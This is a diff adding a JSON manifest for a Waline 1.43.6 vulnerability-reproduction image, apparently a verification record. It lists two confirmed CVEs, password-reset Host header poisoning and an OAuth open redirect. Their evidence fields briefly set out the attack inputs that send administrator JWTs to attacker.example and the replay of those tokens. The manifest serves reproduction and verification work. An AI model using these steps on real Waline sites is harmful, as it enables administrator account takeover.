@@ -1,0 +1,56 @@
+{
+  "schema": 1,
+  "software": "Waline",
+  "version": "1.43.6",
+  "image": {
+    "tag": "waline:1.43.6-day031",
+    "digest": "sha256:a989ea78e92c85b6ecc560c69c101e3dfa2f2aa9904f0e8a76f3fce507b94836",
+    "role": "repro",
+    "tar_sha256": "6a8e601dbf0387b8d43a7cd07a6cc72e83c96c3ddd6298d42b4d15e02427c763",
+    "tar_bytes": 573128192,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1315200333,
+      "after_bytes": 547164094,
+      "methods": [
+        "multi-stage-build",
+        "drop-build-toolchain",
+        "npm-cache-clean",
+        "drop-tests-and-docs",
+        "copy-chown-without-chown-layer"
+      ],
+      "verified_digest": "sha256:a989ea78e92c85b6ecc560c69c101e3dfa2f2aa9904f0e8a76f3fce507b94836"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-160105",
+      "verdict": "PASS",
+      "evidence": "Host: attacker.example 使重置邮件链接变为 http://attacker.example/ui/profile?token=<leaked JWT>（对照正常 Host 链接为 http://127.0.0.1:28360/ui/profile?token=<...>）；用泄露 token 重放 GET /api/user?email=victim@example.test 返回 200 且 email=victim@example.test, type=administrator；无 token/伪造 token 均 401；mail seq 3->4",
+      "verified_on": "sha256:a989ea78e92c85b6ecc560c69c101e3dfa2f2aa9904f0e8a76f3fce507b94836",
+      "verified_at": "2026-12-27T02:50:13Z",
+      "nonce": "RV-6efc99dcbb8fc0568d94f68a",
+      "poc": "poc/cve-2026-160105.py",
+      "pcap": "evidence/CVE-2026-160105.pcap",
+      "pcap_sha256": "d9ce9db5f8b21fdb83eb690622b5e63414f15f7ae71d52afbdc2155cfb295696",
+      "pcap_packets": 116,
+      "title": "Waline @waline/vercel 1.43.6 password reset Host header poisoning leaks reset JWT to attacker host (admin takeover when SERVER_URL is unset)",
+      "report": "REPORT-CVE-2026-160105.md"
+    },
+    {
+      "id": "CVE-2026-154829",
+      "verdict": "PASS",
+      "evidence": "GET /api/oauth?type=github&redirect=http://attacker.example/ 经 mock OAuth 回调后响应 302 Location http://attacker.example/?token=<victim JWT>（对照相对 redirect 最终 Location 为同源 /ui/profile?token=<...>）；用泄露 token 重放 GET /api/user?email=victim@example.test 返回 200 且 email=victim@example.test, type=administrator；无 token/伪造 token 均 401",
+      "verified_on": "sha256:a989ea78e92c85b6ecc560c69c101e3dfa2f2aa9904f0e8a76f3fce507b94836",
+      "verified_at": "2026-12-27T02:50:18Z",
+      "nonce": "RV-0dfd8722d3eabad1ecd5fba7",
+      "poc": "poc/cve-2026-154829.py",
+      "pcap": "evidence/CVE-2026-154829.pcap",
+      "pcap_sha256": "94974cba882c71eb4c4dec7ec7caf1b798c02ff1aa475681cd4af0a107ef885f",
+      "pcap_packets": 204,
+      "title": "Waline @waline/vercel 1.43.6 OAuth callback open redirect leaks victim JWT to attacker host (admin account takeover)",
+      "report": "REPORT-CVE-2026-154829.md",
+      "discovered_from": "CVE-2026-160105"
+    }
+  ]
+}
